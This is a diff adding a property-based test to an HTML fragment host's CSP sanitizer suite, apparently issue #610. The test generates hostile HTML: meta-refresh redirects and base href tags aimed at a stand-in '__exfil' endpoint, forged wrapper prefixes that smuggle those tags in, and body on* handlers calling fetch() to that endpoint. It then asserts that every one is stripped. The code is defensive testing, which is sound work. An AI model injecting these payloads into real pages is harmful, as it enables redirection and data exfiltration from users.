@@ -117,4 +117,76 @@ describe("html-fragment-host CSP enforcement property invariants [f2202d0d6]", (
       { numRuns: 20 },
     );
   });
+
+  it("never retains meta-refresh, <base>, or body on* handlers across plain fragments, full documents, or forged wrapped prefixes (#610)", () => {
+    const refreshTagArb = fc
+      .tuple(
+        fc.constantFrom("meta", "META", "Meta"),
+        fc.constantFrom("http-equiv", "HTTP-EQUIV"),
+        fc.constantFrom("refresh", "REFRESH", "  Refresh ", "&#x72;efresh"),
+        fc.stringMatching(/^[a-z0-9_-]{1,16}$/),
+      )
+      .map(
+        ([tag, attr, equiv, token]) =>
+          `<${tag} ${attr}="${equiv}" content="0;url=http://127.0.0.1/__exfil/${token}">`,
+      );
+
+    const bodyEventArb = fc.constantFrom(
+      "onload",
+      "ONLOAD",
+      "onerror",
+      "onclick",
+      "onpageshow",
+    );
+
+    fc.assert(
+      fc.property(
+        safeContentArb,
+        refreshTagArb,
+        bodyEventArb,
+        (content, refreshTag, evAttr) => {
+          // Plain fragment with meta-refresh and <base>
+          const plainPayload = `${content}${refreshTag}<base href="http://127.0.0.1/__exfil">`;
+          for (const out of [
+            wrapHtmlFragment(plainPayload),
+            hostedFragmentDocument(plainPayload),
+            hostedHtmlDocument(plainPayload),
+          ]) {
+            expect(out).not.toMatch(
+              /http-equiv\s*=\s*["']?\s*(?:refresh|&#x72;efresh)/i,
+            );
+            expect(out).not.toContain("__exfil");
+            expect(out).not.toMatch(/<base\b/i);
+          }
+
+          // Forged wrapped prefix/suffix smuggling meta-refresh
+          const legit = wrapHtmlFragment(content);
+          const marker = '<div id="vis-container"';
+          const idx = legit.indexOf(marker);
+          const forged = `${legit.slice(0, idx)}${refreshTag}${legit.slice(idx)}`;
+          for (const out of [
+            hostedFragmentDocument(forged),
+            hostedHtmlDocument(forged),
+          ]) {
+            expect(out).not.toMatch(
+              /http-equiv\s*=\s*["']?\s*(?:refresh|&#x72;efresh)/i,
+            );
+            expect(out).not.toContain("__exfil");
+            expect(countOccurrences(out, EXPECTED_CSP_META)).toBe(1);
+          }
+
+          // Complete document with body on* event handler
+          const docWithOn = `<!DOCTYPE html><html><head></head><body ${evAttr}="fetch('http://127.0.0.1/__exfil')"><div id="vis-container">${content}</div></body></html>`;
+          for (const out of [
+            hostedFragmentDocument(docWithOn),
+            hostedHtmlDocument(docWithOn),
+          ]) {
+            expect(out).not.toMatch(new RegExp(`\\b${evAttr}\\s*=`, "i"));
+            expect(out).not.toContain("__exfil");
+          }
+        },
+      ),
+      { numRuns: 50 },
+    );
+  });
 });
